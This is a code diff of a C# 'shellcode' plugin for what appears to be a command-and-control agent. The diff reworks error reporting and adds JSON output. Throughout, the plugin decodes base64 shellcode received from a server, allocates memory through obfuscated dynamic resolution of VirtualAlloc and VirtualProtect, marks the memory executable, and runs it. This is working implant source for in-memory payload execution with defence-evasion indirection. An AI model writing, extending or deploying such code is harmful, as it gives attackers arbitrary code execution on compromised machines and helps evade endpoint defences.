@@ -1,17 +1,28 @@
-﻿using System.Net;
+﻿using System;
+using System.Collections.Generic;
 using System.Runtime.InteropServices;
-using System.Text;
-using System.Linq;
-using System.Net.NetworkInformation;
+using System.Text.Json.Serialization;
 using Agent.Interfaces;
 using Agent.Models;
-using Agent.Utilities;
-using System.Text.Json;
 using Invoker.Dynamic;
-using System;
 
 namespace Agent
 {
+    internal sealed class ShellcodeOutput
+    {
+        [JsonPropertyName("executed")]
+        public bool Executed { get; set; }
+
+        [JsonPropertyName("size")]
+        public int Size { get; set; }
+    }
+
+    [JsonSourceGenerationOptions(WriteIndented = false)]
+    [JsonSerializable(typeof(ShellcodeOutput))]
+    internal partial class ShellcodeJsonContext : JsonSerializerContext
+    {
+    }
+
     public class Plugin : IPlugin
     {
         public string Name => "shellcode";
@@ -42,131 +53,92 @@ namespace Agent
         }
         public async Task Execute(ServerJob job)
         {
-
-            List<string> resolvFuncs = new List<string>()
-            {
-                "vp",
-                "va"
-            };
-
-            if (!Resolver.TryResolveFuncs(resolvFuncs, "k32", out var err))
-            {
-                messageManager.WriteLine(err, job.task.id, true, "error");
-                return;
-            }
-
-            ShellcodeArgs? args;
             try
             {
-                args = WireJson.Deserialize<ShellcodeArgs>(job.task.parameters);
-            }
-            catch (Exception e)
-            {
-                messageManager.AddTaskResponse(new TaskResponse()
+                List<string> resolvFuncs = new List<string>()
                 {
-                    completed = true,
-                    user_output = $"Failed to parse arguments: {e.Message}",
-                    task_id = job.task.id,
-                    status = "error"
-                });
-                return;
-            }
+                    "vp",
+                    "va"
+                };
 
-            if (args is null)
-            {
-                messageManager.AddTaskResponse(new TaskResponse()
+                if (!Resolver.TryResolveFuncs(resolvFuncs, "k32", out var err))
                 {
-                    completed = true,
-                    user_output = "Invalid arguments.",
-                    task_id = job.task.id,
-                    status = "error"
-                });
-                return;
-            }
+                    messageManager.WriteError(job.task.id, err, "resolve_error");
+                    return;
+                }
 
-            if (!args.Validate())
-            {
-                messageManager.AddTaskResponse(new TaskResponse()
+                ShellcodeArgs? args;
+                try
                 {
-                    completed = true,
-                    user_output = "Missing Shellcode Bytes",
-                    task_id = job.task.id,
-                    status = "error"
-                });
-                return;
-            }
-
-            byte[] buffer;
-            try
-            {
-                buffer = Convert.FromBase64String(args.asm);
-            }
-            catch (Exception e)
-            {
-                messageManager.AddTaskResponse(new TaskResponse()
+                    args = WireJson.Deserialize<ShellcodeArgs>(job.task.parameters);
+                }
+                catch (Exception e)
                 {
-                    completed = true,
-                    user_output = $"Failed to decode Base64 bytes: {e.Message}",
-                    task_id = job.task.id,
-                    status = "error"
-                });
-                return;
-            }
-            object[] vaParams = new object[] { IntPtr.Zero, (uint)buffer.Length, (uint)0x1000, (uint)0x04 };
-            IntPtr bufAddr = Generic.InvokeFunc<IntPtr>(Resolver.GetFunc("va"), typeof(VADelegate), ref vaParams);
+                    messageManager.WriteError(job.task.id, $"Failed to parse arguments: {e.Message}", "invalid_arguments");
+                    return;
+                }
 
-            if (bufAddr == IntPtr.Zero)
-            {
-                messageManager.AddTaskResponse(new TaskResponse()
+                if (args is null)
                 {
-                    completed = true,
-                    user_output = $"err VirtualAlloc ({Marshal.GetLastPInvokeError()})",
-                    task_id = job.task.id,
-                    status = "error"
-                });
-                return;
-            }
+                    messageManager.WriteError(job.task.id, "Invalid arguments.", "invalid_arguments");
+                    return;
+                }
 
-            Marshal.Copy(buffer, 0, bufAddr, buffer.Length);
-
-            uint oldProtect = 0;
-            object[] vpParams = new object[] { bufAddr, (UIntPtr)buffer.Length, (uint)0x20, oldProtect };
-
-            bool result = Generic.InvokeFunc<bool>(Resolver.GetFunc("vp"), typeof(VPDelegate), ref vpParams);
-            if (!result)
-            {
-                messageManager.AddTaskResponse(new TaskResponse()
+                if (!args.Validate())
                 {
-                    completed = true,
-                    user_output = $"err VirtualProtect ({Marshal.GetLastPInvokeError()})",
-                    task_id = job.task.id,
-                    status = "error"
-                });
-                return;
-            }
+                    messageManager.WriteError(job.task.id, "Missing Shellcode Bytes", "invalid_arguments");
+                    return;
+                }
 
-            // Create a delegate to the shellcode
-            BufferDelegate shellcodeDelegate = (BufferDelegate)Marshal.GetDelegateForFunctionPointer(bufAddr, typeof(BufferDelegate));
-            try
-            {
+                byte[] buffer;
+                try
+                {
+                    buffer = Convert.FromBase64String(args.asm);
+                }
+                catch (Exception e)
+                {
+                    messageManager.WriteError(job.task.id, $"Failed to decode Base64 bytes: {e.Message}", "invalid_base64");
+                    return;
+                }
+
+                object[] vaParams = new object[] { IntPtr.Zero, (uint)buffer.Length, (uint)0x1000, (uint)0x04 };
+                IntPtr bufAddr = Generic.InvokeFunc<IntPtr>(Resolver.GetFunc("va"), typeof(VADelegate), ref vaParams);
+
+                if (bufAddr == IntPtr.Zero)
+                {
+                    messageManager.WriteError(job.task.id, $"VirtualAlloc failed ({Marshal.GetLastPInvokeError()})", "virtual_alloc_failed");
+                    return;
+                }
+
+                Marshal.Copy(buffer, 0, bufAddr, buffer.Length);
+
+                uint oldProtect = 0;
+                object[] vpParams = new object[] { bufAddr, (UIntPtr)buffer.Length, (uint)0x20, oldProtect };
+
+                bool result = Generic.InvokeFunc<bool>(Resolver.GetFunc("vp"), typeof(VPDelegate), ref vpParams);
+                if (!result)
+                {
+                    messageManager.WriteError(job.task.id, $"VirtualProtect failed ({Marshal.GetLastPInvokeError()})", "virtual_protect_failed");
+                    return;
+                }
+
+                // Create a delegate to the shellcode
+                BufferDelegate shellcodeDelegate = (BufferDelegate)Marshal.GetDelegateForFunctionPointer(bufAddr, typeof(BufferDelegate));
                 shellcodeDelegate.Invoke();
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    completed = true,
-                    user_output = "Execution completed.",
-                    task_id = job.task.id,
-                    status = "success"
-                });
+                messageManager.WriteJson(
+                    job.task.id,
+                    new ShellcodeOutput
+                    {
+                        Executed = true,
+                        Size = buffer.Length,
+                    },
+                    ShellcodeJsonContext.Default.ShellcodeOutput,
+                    completed: true,
+                    status: "success");
             }
             catch (Exception e)
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    completed = true,
-                    user_output = e.ToString(),
-                    task_id = job.task.id,
-                    status = "error"
-                });
+                messageManager.WriteError(job.task.id, e.ToString(), "shellcode_execution_error");
             }
         }
     }
